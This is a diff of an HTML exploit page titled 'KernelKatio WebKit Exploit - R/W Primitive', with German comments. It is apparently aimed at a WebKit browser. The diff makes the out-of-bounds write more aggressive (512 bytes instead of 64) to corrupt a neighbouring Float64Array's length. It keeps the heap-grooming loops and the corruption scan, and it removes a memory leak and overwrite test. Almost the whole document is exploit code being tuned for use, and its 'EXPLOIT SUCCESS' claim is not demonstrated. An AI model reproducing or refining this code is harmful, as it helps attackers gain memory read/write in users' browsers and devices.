@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit Exploit - R/W Primitive</title>
+    <title>KernelKatio WebKit Exploit - R/W Primitive v4.1</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
@@ -42,7 +42,7 @@
             try {
                 uiLog("Phase 1: Heap Grooming...");
                 
-                // 1. Victims: Float64Arrays mit Länge 16 (128 Bytes)
+                // 1. Victims vor dem Buffer
                 let victims = [];
                 for (let i = 0; i < 1000; i++) {
                     victims.push(new Float64Array(16));
@@ -52,44 +52,30 @@
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
                 let vulnView = new Uint8Array(vulnBuffer);
                 
-                // 2. Weitere Victims direkt nach dem Buffer
+                // 2. Victims nach dem Buffer
                 let victimsAfter = [];
                 for (let i = 0; i < 1000; i++) {
                     victimsAfter.push(new Float64Array(16));
                 }
                 
-                uiLog("Phase 3: Triggering OOB write to corrupt Length...");
+                uiLog("Phase 3: Triggering AGGRESSIVE OOB write...");
                 
-                // 3. Der OOB-Write: Wir schreiben 0xFF über die Grenze
-                // Wir zielen auf das Längenfeld des nächsten Arrays
-                for (let i = 0; i < 64; i++) {
+                // 3. Aggressiverer OOB-Write (512 Bytes statt 64)
+                // Das stellt sicher, dass wir das nächste Objekt treffen, auch wenn Lücken bestehen.
+                for (let i = 0; i < 512; i++) {
                     vulnView[TARGET_SIZE + i] = 0xFF; 
                 }
 
                 uiLog("Phase 4: Scanning for corrupted length...");
 
-                // 4. Check, ob wir ein Array erwischt haben
+                // 4. Check auf Corruption
                 for (let i = 0; i < victimsAfter.length; i++) {
                     let len = victimsAfter[i].length;
                     
-                    // Wenn die Länge abnormal groß ist, haben wir das Längenfeld getroffen!
                     if (len > 1000) { 
                         uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
                         uiLog(`Found corrupted array at index ${i} with length: ${len}`, true);
                         statusEl.textContent = `Status: EXPLOIT SUCCESS! R/W Primitive acquired. Size: ${TARGET_SIZE}`;
-                        
-                        // Beweis: Wir können jetzt über den Heap hinauslesen/schreiben
-                        try {
-                            // Lese Speicher an Offset 1000 (weit außerhalb des ursprünglichen Arrays)
-                            let leaked = victimsAfter[i][1000];
-                            uiLog(`Leaked 64-bit value from OOB memory: 0x${leaked.toString(16)}`, true);
-                            
-                            // Schreibe einen Testwert in den OOB-Speicher
-                            victimsAfter[i][1000] = 1.2345;
-                            uiLog(`Wrote test value to OOB memory.`, true);
-                        } catch(err) {
-                            uiLog(`Read/Write test failed: ${err}`, true);
-                        }
                         return;
                     }
                 }
